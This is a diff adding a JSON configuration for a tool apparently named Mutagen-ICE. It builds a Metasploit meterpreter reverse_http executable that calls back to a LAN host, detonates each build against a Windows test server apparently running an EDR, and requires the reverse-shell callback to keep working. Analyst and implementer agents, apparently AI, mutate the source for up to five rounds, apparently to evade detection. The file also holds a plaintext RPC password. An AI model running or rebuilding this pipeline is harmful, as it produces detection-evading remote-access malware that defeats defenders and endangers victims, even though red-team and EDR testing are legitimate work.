@@ -1,0 +1,60 @@
+{
+  "project_id": "metasploit",
+
+  "source_path": "/home/dobin/repos/metasploit-framework",
+  "repo_path": "/home/dobin/repos/Mutagen-ICE/.mutagen/metasploit/repo",
+  "work_dir": "/home/dobin/repos/Mutagen-ICE/.mutagen/metasploit",
+
+  "build_command": [
+    "/home/dobin/repos/Mutagen-ICE/plugin/metasploit/agent_compile.py",
+    "--root", ".",
+    "--payload", "windows/x64/meterpreter/reverse_http",
+    "--lhost", "192.168.88.13",
+    "--lport", "8888",
+    "--format", "exe",
+    "--out", "tmp/msf_http_8888.exe"
+  ],
+  "exe_path": "tmp/msf_http_8888.exe",
+
+  "oracle_command": [
+    "python3", "/home/dobin/repos/detonate.py",
+    "--file", "{exe}",
+    "--server", "http://windev.lan:8080",
+    "--json"
+  ],
+
+  "functionality_check": {
+    "enabled": true,
+    "droppath": "C:\\rededr\\data",
+    "runtime_s": 10,
+    "timeout_s": 120,
+    "require_callback": true,
+    "callback": {
+      "type": "metasploit",
+      "timeout_s": 60,
+      "poll_interval_s": 1,
+      "host": "127.0.0.1",
+      "port": 55552,
+      "endpoint": "/api/",
+      "username": "msf",
+      "password": "mutagen",
+      "ssl": false,
+      "verify_tls": false,
+      "request_timeout_s": 10
+    }
+  },
+
+  "base_ref": "HEAD",
+  "max_iterations": 5,
+  "analyst_agent": "analyst",
+  "implementer_agent": "implementer",
+
+  "copy_exclude": [
+    ".git", ".bundle", "tmp", "log", "dist",
+    "msf_http_8888.exe",
+    "__pycache__", "*.pyc", "*.pyo", ".pytest_cache", "*.log"
+  ],
+
+  "threat_intel": true,
+  "threat_intel_url": "https://defendersearch.r00ted.ch/api/threat"
+}
